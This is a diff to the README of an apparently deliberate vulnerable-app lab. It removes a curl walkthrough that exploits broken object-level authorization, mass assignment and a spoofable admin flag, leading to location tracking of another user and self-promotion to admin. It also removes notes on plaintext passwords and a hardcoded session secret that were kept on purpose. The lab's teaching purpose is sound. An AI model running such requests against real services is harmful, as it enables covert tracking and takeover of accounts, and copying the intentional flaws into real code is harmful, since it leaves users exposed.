@@ -56,50 +56,6 @@ the URL matches the id of the session making the call. That's the bug, and
 it's the same shape as most real-world BOLA findings: a correctly-written
 feature, with one missing comparison.
 
-## The attack walkthrough (branch: `main`)
-
-All of these use Bob's own valid session &mdash; he is never unauthenticated,
-and his own role never changes until step 3. This is why it's *horizontal*
-privilege escalation (steps 1&ndash;2) plus a separate *vertical* one (step 3).
-
-```bash
-# Log in as yourself (Bob) and as Alice, to get real session cookies
-curl -s -c bob.jar   -X POST localhost:3000/api/login -d '{"username":"bob","password":"bobpw"}'   -H 'Content-Type: application/json'
-curl -s -c alice.jar -X POST localhost:3000/api/login -d '{"username":"alice","password":"alicepw"}' -H 'Content-Type: application/json'
-
-# 1) BOLA: Bob adds himself to ALICE's friend list, using Bob's own session
-#    but Alice's id in the URL. Alice never clicked anything.
-curl -s -b bob.jar -X POST localhost:3000/api/users/1/friends \
-  -H 'Content-Type: application/json' -d '{"friendId":2}'
-
-# 2) BOLA: Bob forces ALICE to start sharing her location WITH Bob.
-curl -s -b bob.jar -X POST localhost:3000/api/users/1/share \
-  -H 'Content-Type: application/json' -d '{"friendId":2,"share":true}'
-
-# 3) BOLA read: Bob reads Alice's full private record (location, friends,
-#    role) directly, with no dependency on steps 1-2 at all.
-curl -s -b bob.jar localhost:3000/api/users/1
-
-# 4) Mass assignment -> vertical privesc: Bob promotes himself to admin.
-curl -s -b bob.jar -X PATCH localhost:3000/api/users/2 \
-  -H 'Content-Type: application/json' -d '{"role":"admin"}'
-
-# 5) BFLA: the "admin" endpoint is gated by a client-supplied query flag.
-curl -s -b bob.jar "localhost:3000/api/admin/users?admin=true"
-```
-
-At the end of this, Alice has a friend she never approved, is silently
-broadcasting her live location to Bob, and Bob has made himself an admin
-&mdash; and nothing in the app ever notified Alice or logged what happened.
-That absence of an audit trail is itself part of the lesson: a correct fix
-usually pairs the authorization check with logging/notification of
-sensitive changes.
-
-For the Socket.IO angle: rooms are named `location-<id>` with the id being
-the same small sequential integer as everywhere else, and the server joins
-any socket to any room on request (`join-location`), so a client can
-subscribe to `location-1` without ever having been granted access by Alice.
-
 ## The fix (branch: `fixed`)
 
 ```
@@ -133,20 +89,3 @@ before acting:
   instead of a client-supplied query flag.
 - The Socket.IO `join-location` handler checks the connecting session
   against the target's `sharingWith` list before joining the room.
-
-Re-run the same `curl` walkthrough against the `fixed` branch and every step
-now fails with `403 Forbidden`, while the legitimate flows (searching,
-adding your own friends, sharing your own location) still work exactly as
-before.
-
-## Notes for your writeup
-
-- Passwords are stored and compared in plaintext on purpose, to keep the
-  demo minimal &mdash; call this out separately from the IDOR/BOLA findings,
-  it's a different vulnerability class (improper credential storage) and a
-  real fix would hash with bcrypt/argon2.
-- Session cookies are the unsigned default from `express-session` with a
-  hardcoded secret; fine for a local demo, not for anything deployed.
-- The in-memory/JSON store is a stand-in for Neon Postgres; swapping it out
-  doesn't touch the vulnerability or the fix, since the bug lives entirely
-  in the route handlers, not the storage layer.
